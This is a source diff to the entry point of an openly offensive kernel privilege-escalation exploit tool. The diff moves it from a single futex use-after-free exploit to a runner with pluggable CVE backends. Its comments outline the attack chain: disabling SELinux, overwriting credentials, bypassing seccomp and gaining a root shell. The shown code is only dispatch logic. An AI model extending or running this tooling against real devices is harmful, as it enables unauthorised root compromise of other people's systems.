@@ -1,13 +1,10 @@
 /*
- * LSPrivilege — CVE-2026-43499 futex PI UAF exploit
+ * LSPrivilege — native profile-driven exploit runner.
  *
- * W1: SELinux permissive -> W2: cred = init_cred -> W3: seccomp bypass ->
- * independent root shell: ksud late-load + module watch.
- *
- * This translation unit is the thin adapter: parse, run the stage sequence and
- * map the outcome to the process exit code. Setup, attack primitives, victim
- * protocol and stage policy live in their own units under lsprivilege::attack,
- * lsprivilege::session::victim, lsprivilege::race and lsprivilege::session::stages.
+ * Supported backends: Dirty Frag (CVE-2026-43284) and UAR (CVE-2026-143466).
+ * Kernel configuration is loaded dynamically from the PRIV1 profile; this
+ * translation unit only parses, dispatches and maps the pipeline result to the
+ * process exit code.
  */
 
 #include "profile/entry.h"
@@ -29,8 +26,8 @@ int main(int argc, char **argv) {
         profile::kernel_offsets decoded = {};
         std::array<char, 256> release_buf{};
         binary_profile::component_ids ids{
-            static_cast<uint16_t>(runtime::FrontendKind::RootChild),
-            static_cast<uint16_t>(runtime::BackendKind::Cve2026_43499),
+            static_cast<uint16_t>(runtime::FrontendKind::Direct),
+            static_cast<uint16_t>(runtime::BackendKind::DirtyFrag),
             0,
         };
 
@@ -85,6 +82,7 @@ int main(int argc, char **argv) {
         }
 
         auto &session = session::g_exploit_session;
+        (void) session.runtime.init();
         /* The component selection comes from the wire; the route field is the
          * fallback when a middleware id was not carried. */
         if (ids.middleware == 0) {
